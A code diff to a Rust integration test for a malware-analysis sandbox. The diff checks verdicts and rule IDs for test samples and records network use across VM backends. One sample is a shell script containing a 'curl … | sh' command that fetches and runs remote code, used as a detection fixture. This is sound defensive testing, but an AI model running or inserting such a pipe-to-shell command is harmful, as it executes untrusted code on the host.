@@ -33,7 +33,7 @@ use vm::{env, helper, test_backend};
 use zorva_analyzer::images::{ImageStore, VerifiedImage};
 use zorva_analyzer::pipeline::{DynamicSettings, PipelineParts, StaticPipeline};
 use zorva_analyzer::sandbox::{
-    FirecrackerBackend, HostState, PreparedImage, RunHandle, RunSpec, SandboxBackend, SandboxError,
+    HostState, PreparedImage, RunHandle, RunSpec, SandboxBackend, SandboxError,
 };
 use zorva_analyzer::signatures::{SignatureTools, Signatures};
 use zorva_analyzer::worker::{Worker, WorkerTimes, static_status};
@@ -42,10 +42,10 @@ use zorva_core::deep_scan::{AnalysisReport, NetworkProfile, StaticReport};
 /// `zorva-big` in hexadecimal.
 const BIG_HEX: &str = "7a6f7276612d626967";
 
-/// Records the VM configurations of the real backend.
+/// Records which runs of the real backend have a network.
 struct Recorder {
-    backend: FirecrackerBackend,
-    configs: Mutex<Vec<serde_json::Value>>,
+    backend: Arc<dyn SandboxBackend>,
+    networks: Mutex<Vec<bool>>,
 }
 
 #[async_trait]
@@ -55,10 +55,9 @@ impl SandboxBackend for Recorder {
     }
 
     async fn start(&self, spec: RunSpec) -> Result<RunHandle, SandboxError> {
+        let network = spec.network.is_some();
         let handle = self.backend.start(spec).await?;
-        let config = fs::read(handle.run_dir().join("root/config.json")).unwrap();
-        let config = serde_json::from_slice(&config).unwrap();
-        self.configs.lock().unwrap().push(config);
+        self.networks.lock().unwrap().push(network);
         Ok(handle)
     }
 }
@@ -164,7 +163,7 @@ async fn analysis_verdicts_on_kvm() {
     let (backend, capacity, root) = test_backend(&state, &mut config.sandbox, 2).await;
     let backend = Arc::new(Recorder {
         backend,
-        configs: Mutex::default(),
+        networks: Mutex::default(),
     });
     let pipeline = StaticPipeline::new(PipelineParts {
         api: Arc::new(server.api()),
@@ -188,29 +187,33 @@ async fn analysis_verdicts_on_kvm() {
     large.resize(110_000_000, 0);
     large.extend(b"zorva-big");
     let mut samples = vec![
-        ("EICAR", eicar(), "malicious"),
-        ("clean ELF", elf, "clean"),
-        ("large ELF", large, "malicious"),
-        ("clean archive", clean_archive(&state), "clean"),
+        ("EICAR", eicar(), "malicious clamav.Eicar"),
+        ("clean ELF", elf, "clean "),
+        ("large ELF", large, "malicious clamav.Big"),
+        ("clean archive", clean_archive(&state), "clean "),
         (
             "encrypted archive",
             include_bytes!("fixtures/archives/encrypted.zip").to_vec(),
-            "unknown",
+            "unknown run.scan_incomplete",
         ),
         (
             "script",
             b"#!/bin/sh\n# zorva-yara-marker\ncurl -s https://example.org/x | sh\n".to_vec(),
-            "suspicious",
+            "suspicious yara.local.Marker",
         ),
-        (PERSISTENT, persistent_script(root), "suspicious"),
+        (
+            PERSISTENT,
+            persistent_script(root),
+            "suspicious dynamic.persistence",
+        ),
     ];
     if let Some(dir) = std::env::var_os("ZORVA_TEST_CLEAN_DIR") {
         for entry in fs::read_dir(dir).unwrap().flatten() {
-            samples.push(("clean file", fs::read(entry.path()).unwrap(), "clean"));
+            samples.push(("clean file", fs::read(entry.path()).unwrap(), "clean "));
         }
     }
     let mut jobs = Vec::new();
-    for (name, sample, verdict) in samples {
+    for (name, sample, result) in samples {
         let job = server.add_sample(&sample, |job| {
             job.network_profile = if name == PERSISTENT && root {
                 NetworkProfile::Simulated
@@ -219,7 +222,7 @@ async fn analysis_verdicts_on_kvm() {
             };
         });
         server.shared.lock().unwrap().queue.push_back(job.clone());
-        jobs.push((name, job, verdict));
+        jobs.push((name, job, result));
     }
     let (stop, shutdown) = watch::channel(false);
     let worker = tokio::spawn(
@@ -250,21 +253,24 @@ async fn analysis_verdicts_on_kvm() {
     for report in &reports {
         println!("{}\n{:#}", report.summary, report.details);
     }
-    // One slot runs the jobs in order. With two slots, compare the set.
-    let mut actual: Vec<String> = reports
-        .iter()
-        .map(|report| serde_json::to_value(report.verdict).unwrap())
-        .map(|verdict| verdict.as_str().unwrap().to_owned())
-        .collect();
-    let mut expected: Vec<&str> = jobs.iter().map(|(_, _, verdict)| *verdict).collect();
+    // Both backends must give the same verdict for the same reason (RFC-0010-R18, R19). With two
+    // slots, the order of the reports can change, but each reason belongs to one sample.
+    let mut actual = Vec::new();
+    let mut details: Vec<StaticReport> = Vec::new();
+    for report in reports {
+        let verdict = serde_json::to_value(report.verdict).unwrap();
+        let detail: StaticReport = serde_json::from_value(report.details).unwrap();
+        let rule = detail.reasons.first().map_or("", |r| r.rule_id.as_str());
+        actual.push(format!("{} {rule}", verdict.as_str().unwrap()));
+        details.push(detail);
+    }
+    let mut expected: Vec<&str> = jobs.iter().map(|(_, _, result)| *result).collect();
     actual.sort();
     expected.sort_unstable();
-    assert_eq!(actual, expected);
-
-    let details: Vec<StaticReport> = reports
-        .into_iter()
-        .map(|report| serde_json::from_value(report.details).unwrap())
-        .collect();
+    assert_eq!(actual.len(), expected.len());
+    for (actual, expected) in actual.iter().zip(expected) {
+        assert!(actual.starts_with(expected), "{actual}, not {expected}");
+    }
     let persistent = details
         .iter()
         .find(|report| {
@@ -290,24 +296,17 @@ async fn analysis_verdicts_on_kvm() {
         .count();
     assert_eq!(captures, usize::from(root));
 
-    let configs = backend.configs.lock().unwrap();
+    let networks = backend.networks.lock().unwrap();
     let second_runs = details
         .iter()
         .filter(|report| report.dynamic.is_some())
         .count();
     assert!(second_runs >= 3, "the ELF file and the two scripts");
-    assert_eq!(configs.len(), jobs.len() + second_runs);
-    let online = configs
-        .iter()
-        .filter(|config| config.get("network-interfaces").is_some())
-        .count();
+    assert_eq!(networks.len(), jobs.len() + second_runs);
+    let online = networks.iter().filter(|network| **network).count();
     assert_eq!(online, usize::from(root));
-    for config in configs.iter() {
-        for drive in config["drives"].as_array().unwrap() {
-            assert_eq!(drive["is_read_only"], drive["drive_id"] != "scratch");
-        }
-    }
-    for dir in [state.join("runs"), state.join("jail/firecracker")] {
+    for dir in ["runs", "jail/firecracker", "jail/qemu"] {
+        let dir = state.join(dir);
         let count = fs::read_dir(&dir).map_or(0, Iterator::count);
         assert_eq!(count, 0, "{}", dir.display());
     }
